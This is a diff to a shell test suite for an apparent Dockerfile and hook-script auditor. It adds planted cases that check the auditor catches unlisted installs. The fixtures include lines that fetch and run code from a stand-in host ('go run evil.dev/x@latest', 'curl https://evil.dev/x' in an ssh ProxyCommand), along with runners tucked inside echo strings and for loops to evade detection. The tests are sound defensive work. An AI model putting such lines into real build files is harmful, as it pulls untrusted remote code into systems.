@@ -53,7 +53,7 @@ awk -v bad="$T/bad" '
   {
     at = index($0, " :: ")
     n = split(substr($0, 1, at ? at - 1 : 0), w, /[[:space:]]+/)
-    if (!at || n < 2 || w[1] !~ /^(floor|default|run)$/ || substr($0, at + 4) !~ /[^[:space:]]/) {
+    if (!at || n < 2 || w[1] !~ /^(floor|default|hook|run)$/ || substr($0, at + 4) !~ /[^[:space:]]/) {
       print "    line " NR ": " $0 > bad; next
     }
     for (i = 2; i <= n; i++) {
@@ -85,7 +85,7 @@ fi
 
 # F3: found under its own tier; a default tool also counts when only a hook runs it.
 _stale=$(awk -F'\t' '
-  FILENAME == ARGV[1] { sub(/^hook/, "default"); hit[$1 "\t" $2] = 1; next }
+  FILENAME == ARGV[1] { hit[$1 "\t" $2] = 1; if ($1 == "hook") hit["default\t" $2] = 1; next }
   !($0 in hit) { print "    " $1 " " $2 }' "$T/names" "$T/entries")
 if [[ -z "$_stale" ]]; then
   pass "F3 every listed tool is still used where the list says"
@@ -108,6 +108,7 @@ apt-get update && apt-get install -y \
 EOF
   # shellcheck disable=SC2016  # planted text, not for this shell to expand
   echo 'apt-get install -y "$1"' > "$T/tree/planted/install-arg"
+  printf '#!/bin/sh\ndolt version\n' > "$T/tree/planted/50-x"
 }
 
 # _plant LABEL WANT FILE AWK -- rewrite FILE in a copy of the tree with the awk
@@ -182,6 +183,28 @@ _plant "S16 a tool pi's boot hook runs is caught" dolt examples/pi/init.d/20-pi 
   '{ print } END { print "dolt version" }'
 _plant "S17 a download in a copied guard file is caught" evil.dev/x cage/guards/ssh/ssh_config \
   '{ print } END { print "ProxyCommand curl https://evil.dev/x" }'
+_plant "S18 a script copied into init.d from any folder is read as a hook" dolt "$DF" \
+  '{ print } END { print "COPY planted/50-x /etc/rip-cage/init.d/50-x" }'
+_plant "S19 a tab after RUN is read" jq-extra "$DF" \
+  '{ print } END { print "RUN\tapt-get install -y jq-extra" }'
+_plant "S20 a tab after COPY is read" jq-extra "$DF" \
+  '{ print } END { print "COPY\tplanted/setup.sh /x" }'
+# shellcheck disable=SC2016  # planted text, not for this shell to expand
+_plant "S21 a runner inside an echo string is caught" cowsay "$DF" \
+  '{ print } END { print "RUN echo \"$(npx -y cowsay)\"" }'
+# shellcheck disable=SC2016  # planted text, not for this shell to expand
+_plant "S22 a runner inside a for list is caught" cowsay "$DF" \
+  '{ print } END { print "RUN for f in $(npx -y cowsay); do true; done" }'
+_plant "S23 go run of a remote package is caught" evil.dev/x "$DF" \
+  '{ print } END { print "RUN go run evil.dev/x@latest" }'
+_plant "S24 cargo binstall is caught" evil-crate "$DF" \
+  '{ print } END { print "RUN cargo binstall evil-crate" }'
+_plant "S25 dpkg --install is caught" /tmp/x.deb "$DF" \
+  '{ print } END { print "RUN dpkg --install /tmp/x.deb" }'
+_plant "S26 uv add is caught" evil-py "$DF" \
+  '{ print } END { print "RUN uv add evil-py" }'
+_plant "S27 a name on the hook tier may not be installed" pi "$DF" \
+  '{ print } END { print "RUN npm install -g pi" }'
 
 # shellcheck disable=SC2016  # planted text, not for this shell to expand
 {
@@ -197,6 +220,9 @@ _unread "U9 an install that names no package stops it" "which packages" 'RUN npm
 _unread "U10 a runner whose package is a variable stops it" "which package" 'RUN npx -y $PKG'
 _unread "U11 a copied script that installs its argument stops it" "planted/install-arg:1" $'COPY planted/install-arg /x\nRUN sh /x jq-extra'
 _unread "U12 a COPY source named by a variable stops it" "COPY source" $'ARG S=planted/setup.sh\nCOPY $S /x'
+_unread "U13 a runner fed by xargs stops it" "which packages" 'RUN echo cowsay | xargs npx -y'
+_unread "U14 a runner given no package stops it" "which packages" 'RUN npx -y'
+_unread "U15 npm ci, which reads a lock file, stops it" "which packages" 'RUN npm ci'
 }
 
 echo "--- Results: ${FAILURES} failure(s) ---"
